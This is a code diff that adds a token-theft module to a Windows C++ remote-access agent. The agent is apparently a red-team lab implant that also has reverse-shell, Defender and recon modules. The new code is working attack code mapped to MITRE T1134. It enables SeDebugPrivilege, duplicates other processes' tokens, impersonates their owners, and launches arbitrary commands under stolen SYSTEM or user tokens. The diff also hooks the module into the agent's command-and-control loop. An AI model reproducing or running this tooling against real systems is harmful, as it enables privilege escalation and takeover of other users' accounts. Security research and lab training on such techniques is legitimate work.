@@ -101,6 +101,7 @@
 #include <pdh.h>
 #include <winreg.h>
 #include <wtsapi32.h>   // WTSQuerySessionInformation — process owner username
+#include <sddl.h>       // ConvertSidToStringSidA — token SIDs (token_mod)
 #include <aclapi.h>     // EXPLICIT_ACCESSA, SetEntriesInAclA, SetNamedSecurityInfoA
 #pragma comment(lib, "wtsapi32.lib")
 #pragma comment(lib, "advapi32.lib")
@@ -1528,6 +1529,251 @@ void cleanup() {
 
 } // namespace notif_mod
 
+// ══════════════════ token_mod — T1134 · abuse of elevated tokens ══════
+// The lab's TOP rung: works only FROM an elevated token (needs
+// SeDebugPrivilege to open other users' processes and SeImpersonate to
+// spend the stolen token). A standard-user agent gets honest refusals —
+// the ladder below it (T1078 creds / UAC vectors) is what unlocks this.
+namespace token_mod {
+
+static std::string sid_str(PSID sid) {
+    LPSTR s = nullptr; std::string out = "?";
+    if (ConvertSidToStringSidA(sid, &s)) { out = s; LocalFree(s); }
+    return out;
+}
+static std::string sid_name(PSID sid) {
+    char nm[256] = {0}, dom[256] = {0};
+    DWORD nl = sizeof(nm), dl = sizeof(dom); SID_NAME_USE u{};
+    if (LookupAccountSidA(nullptr, sid, nm, &nl, dom, &dl, &u))
+        return std::string(dom) + "\\" + nm;
+    return "";
+}
+static bool tok_field(HANDLE tok, TOKEN_INFORMATION_CLASS cls,
+                      void* out, DWORD outlen) {
+    DWORD need = 0;
+    return GetTokenInformation(tok, cls, out, outlen, &need) != FALSE;
+}
+// Identity NOW in effect on this thread (impersonation-aware).
+static std::string current_identity(bool* elevated = nullptr) {
+    HANDLE tok = nullptr;
+    if (!OpenThreadToken(GetCurrentThread(), TOKEN_QUERY, TRUE, &tok)) {
+        if (GetLastError() != ERROR_NO_TOKEN) return "?";
+        if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &tok)) return "?";
+        if (elevated) { TOKEN_ELEVATION ev{};
+            if (tok_field(tok, TokenElevation, &ev, sizeof(ev)))
+                *elevated = ev.TokenIsElevated != 0; }
+        CloseHandle(tok);
+        HANDLE t2 = nullptr;   // re-walk: thread token may exist after all
+        if (!OpenThreadToken(GetCurrentThread(), TOKEN_QUERY, TRUE, &t2))
+            return elevated ? *elevated ? "elevated-self" : "self" : "self";
+        tok = t2;
+    }
+    std::string out = "?";
+    DWORD need = 0;
+    if (GetTokenInformation(tok, TokenUser, nullptr, 0, &need) || need) {
+        std::vector<char> buf(need);
+        if (GetTokenInformation(tok, TokenUser, buf.data(), need, &need)) {
+            auto* tu = (TOKEN_USER*)buf.data();
+            out = sid_name(tu->User.Sid);
+            if (out.empty()) out = sid_str(tu->User.Sid);
+        }
+    }
+    if (elevated) { TOKEN_ELEVATION ev{};
+        *elevated = tok_field(tok, TokenElevation, &ev, sizeof(ev)) && ev.TokenIsElevated; }
+    CloseHandle(tok);
+    return out;
+}
+static bool holds_priv(const char* name) {
+    HANDLE tok = nullptr;
+    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &tok)) return false;
+    DWORD need = 0; bool held = false; LUID want{};
+    LookupPrivilegeValueA(nullptr, name, &want);
+    GetTokenInformation(tok, TokenPrivileges, nullptr, 0, &need);
+    if (need) { std::vector<char> buf(need);
+        if (GetTokenInformation(tok, TokenPrivileges, buf.data(), need, &need)) {
+            auto* tp = (TOKEN_PRIVILEGES*)buf.data();
+            for (DWORD i = 0; i < tp->PrivilegeCount; i++)
+                if (tp->Privileges[i].Luid.LowPart  == want.LowPart &&
+                    tp->Privileges[i].Luid.HighPart == want.HighPart)
+                    { held = true; break; }
+        } }
+    CloseHandle(tok); return held;
+}
+static bool enable_priv(const char* name) {
+    HANDLE tok = nullptr;
+    if (!OpenProcessToken(GetCurrentProcess(),
+                          TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &tok)) return false;
+    LUID luid{};
+    bool got = LookupPrivilegeValueA(nullptr, name, &luid) != 0;
+    TOKEN_PRIVILEGES tp{}; tp.PrivilegeCount = 1;
+    tp.Privileges[0].Luid = luid; tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+    BOOL adj = AdjustTokenPrivileges(tok, FALSE, &tp, 0, nullptr, nullptr);
+    DWORD err = got ? GetLastError() : ERROR_NO_SUCH_PRIVILEGE;
+    CloseHandle(tok);
+    return got && adj && err == ERROR_SUCCESS;
+}
+struct Tok { bool ok = false; std::string user, sid; DWORD elev = 0; };
+static Tok proc_token(DWORD pid, bool query_only, DWORD* oerr) {
+    Tok t;
+    HANDLE h = OpenProcess(query_only ? PROCESS_QUERY_LIMITED_INFORMATION
+                                      : PROCESS_QUERY_LIMITED_INFORMATION,
+                           FALSE, pid);
+    if (!h) { if (oerr) *oerr = GetLastError(); return t; }
+    HANDLE tok = nullptr;
+    if (!OpenProcessToken(h, TOKEN_QUERY, &tok)) {
+        if (oerr) *oerr = GetLastError(); CloseHandle(h); return t; }
+    CloseHandle(h);
+    DWORD need = 0;
+    if (GetTokenInformation(tok, TokenUser, nullptr, 0, &need) || need) {
+        std::vector<char> buf(need);
+        if (GetTokenInformation(tok, TokenUser, buf.data(), need, &need)) {
+            auto* tu = (TOKEN_USER*)buf.data();
+            t.sid = sid_str(tu->User.Sid); t.user = sid_name(tu->User.Sid);
+            if (t.user.empty()) t.user = t.sid;
+            t.ok = true;
+        }
+    }
+    TOKEN_ELEVATION_TYPE et{};
+    if (tok_field(tok, TokenElevationType, &et, sizeof(et))) t.elev = (DWORD)et;
+    CloseHandle(tok);
+    return t;
+}
+// Duplicate target token as an IMPERSONATION token (the classic theft step).
+static HANDLE dup_theft(DWORD pid, std::string& err) {
+    enable_priv(SE_DEBUG_NAME);            // best effort; fails soft if unheld
+    HANDLE h = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, FALSE, pid);
+    if (!h) {
+        err = "OpenProcess(" + std::to_string(pid) + ") err=" + std::to_string(GetLastError()) +
+              " — opening another user's/SYSTEM process needs SeDebugPrivilege => this agent "
+              "must already be elevated (T1078 runas or a UAC vector first).";
+        return nullptr;
+    }
+    HANDLE tok = nullptr, dup = nullptr;
+    if (!OpenProcessToken(h, TOKEN_QUERY | TOKEN_DUPLICATE | TOKEN_IMPERSONATE, &tok)) {
+        err = "OpenProcessToken err=" + std::to_string(GetLastError()) +
+              " (SeDebug held: " + (holds_priv(SE_DEBUG_NAME) ? "yes" : "NO") + ")";
+        CloseHandle(h); return nullptr;
+    }
+    CloseHandle(h);
+    if (!DuplicateTokenEx(tok, MAXIMUM_ALLOWED, nullptr, SecurityImpersonation,
+                          TokenImpersonation, &dup)) {
+        err = "DuplicateTokenEx err=" + std::to_string(GetLastError());
+        CloseHandle(tok); return nullptr;
+    }
+    CloseHandle(tok);
+    return dup;
+}
+
+json::Value handle(const json::Value& p) {
+    std::string action = p["action"].str();
+
+    if (action == "whoami") {
+        bool elev = false; std::string who = current_identity(&elev);
+        DWORD sess = 0; ProcessIdToSessionId(GetCurrentProcessId(), &sess);
+        return json::ok_resp({
+            {"identity",  json::Value(who)},
+            {"elevated",  json::Value(elev)},
+            {"pid",       json::Value((double)GetCurrentProcessId())},
+            {"session",   json::Value((double)sess)},
+            {"se_debug_held",      json::Value(holds_priv(SE_DEBUG_NAME))},
+            {"se_impersonate_held",json::Value(holds_priv(SE_IMPERSONATE_NAME))},
+            {"note", json::Value(std::string("token theft rung requires BOTH se_debug and "
+                   "se_impersonate => elevated agent only; standard foothold = honest refusal"))},
+        });
+    }
+
+    if (action == "list") {
+        json::Array rows; int capped = 0;
+        HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if (snap == INVALID_HANDLE_VALUE) return json::err_resp("snapshot failed");
+        PROCESSENTRY32W pe{}; pe.dwSize = sizeof(pe);
+        if (Process32FirstW(snap, &pe)) do {
+            if (capped++ >= 250) break;
+            DWORD oe = 0;
+            Tok t = proc_token(pe.th32ProcessID, true, &oe);
+            std::wstring wp(pe.szExeFile);
+            std::string nm; for (wchar_t wc : wp) nm += (char)wc;
+            json::Object r;
+            r["pid"]   = json::Value((double)pe.th32ProcessID);
+            r["name"]  = json::Value(nm);
+            r["user"]  = json::Value(t.ok ? t.user : std::string("(locked err " + std::to_string(oe) + ")"));
+            r["token_elevation_type"] = json::Value((double)t.elev);
+            rows.push_back(json::Value(r));
+        } while (Process32NextW(snap, &pe));
+        CloseHandle(snap);
+        return json::ok_resp({{"processes", json::Value(rows)},
+                              {"self", json::Value(current_identity())}});
+    }
+
+    if (action == "steal") {
+        DWORD pid = (DWORD)p["pid"].num(0);
+        if (!pid) return json::err_resp("steal needs {pid}");
+        bool persist = p["persist"].boolean(false);
+        std::string err; HANDLE dup = dup_theft(pid, err);
+        if (!dup) return json::err_resp(err);
+        std::string who = "?";
+        DWORD need = 0;
+        if (GetTokenInformation(dup, TokenUser, nullptr, 0, &need) || need) {
+            std::vector<char> buf(need);
+            if (GetTokenInformation(dup, TokenUser, buf.data(), need, &need)) {
+                auto* tu = (TOKEN_USER*)buf.data();
+                who = sid_name(tu->User.Sid); if (who.empty()) who = sid_str(tu->User.Sid);
+            }
+        }
+        BOOL imp = ImpersonateLoggedOnUser(dup);
+        std::string now = current_identity();       // thread now wears the stolen token
+        if (!persist) RevertToSelf();               // proof, not sticky state
+        CloseHandle(dup);
+        if (!imp) return json::err_resp("ImpersonateLoggedOnUser err=" + std::to_string(GetLastError()));
+        return json::ok_resp({
+            {"stolen_from_pid", json::Value((double)pid)},
+            {"token_user",      json::Value(who)},
+            {"impersonated_as", json::Value(now)},
+            {"persisting",      json::Value(persist)},
+            {"mitre",           json::Value(std::string("T1134"))},
+        });
+    }
+
+    if (action == "spawn") {
+        DWORD pid = (DWORD)p["pid"].num(0);
+        std::string cmd = p["cmd"].str();
+        if (!pid || cmd.empty()) return json::err_resp("spawn needs {pid, cmd}");
+        std::string err; HANDLE dup = dup_theft(pid, err);
+        if (!dup) return json::err_resp(err);
+        if (!enable_priv(SE_IMPERSONATE_NAME) && !holds_priv(SE_IMPERSONATE_NAME)) {
+            CloseHandle(dup);
+            return json::err_resp("SeImpersonatePrivilege unavailable — spending a stolen "
+                                  "token needs an ELEVATED agent (T1134.002 gate)");
+        }
+        STARTUPINFOW si{}; si.cb = sizeof(si); PROCESS_INFORMATION pi{};
+        std::wstring w; for (unsigned char c : cmd) w += (wchar_t)c;
+        BOOL ok = CreateProcessWithTokenW(dup, LOGON_WITH_PROFILE, nullptr, &w[0],
+                                          CREATE_NEW_CONSOLE, nullptr, nullptr, &si, &pi);
+        DWORD e = GetLastError(); CloseHandle(dup);
+        if (!ok) return json::err_resp("CreateProcessWithTokenW err=" + std::to_string(e) +
+            " (from SYSTEM targets the agent must be admin-High; from other-users' "
+            "targets the caller needs rights too)");
+        std::string target = proc_token(pid, true, nullptr).user;
+        CloseHandle(pi.hThread); CloseHandle(pi.hProcess);
+        return json::ok_resp({
+            {"child_pid",   json::Value((double)pi.dwProcessId)},
+            {"ran_as",      json::Value(target)},
+            {"mitre",       json::Value(std::string("T1134.002"))},
+            {"proof",       json::Value(std::string("Get integrity of child: whoami /groups on it, "
+                                     "or 'token list' and look for the child's owner"))},
+        });
+    }
+
+    if (action == "revert") {
+        RevertToSelf();
+        return json::ok_resp({{"identity", json::Value(current_identity())},
+                              {"message", json::Value(std::string("thread impersonation cleared"))}});
+    }
+    return json::err_resp("token action must be whoami|list|steal|spawn|revert");
+}
+
+} // namespace token_mod
+
 
 // ─────────────────────────────────────────────────────────────────────────────
 // Module 6 — Reverse Shell
@@ -2504,6 +2750,7 @@ static void agent_loop() {
                 else if (module == "shell")     result = shell_mod::handle(payload);
                 else if (module == "defender")  result = defender_mod::handle(payload);
                 else if (module == "recon")     result = recon_mod::handle(payload);
+                else if (module == "token")     result = token_mod::handle(payload);
                 else result = json::err_resp("Unknown module: " + module);
             } catch (const std::exception& e) {
                 result = json::err_resp(std::string("handler threw: ") + e.what());
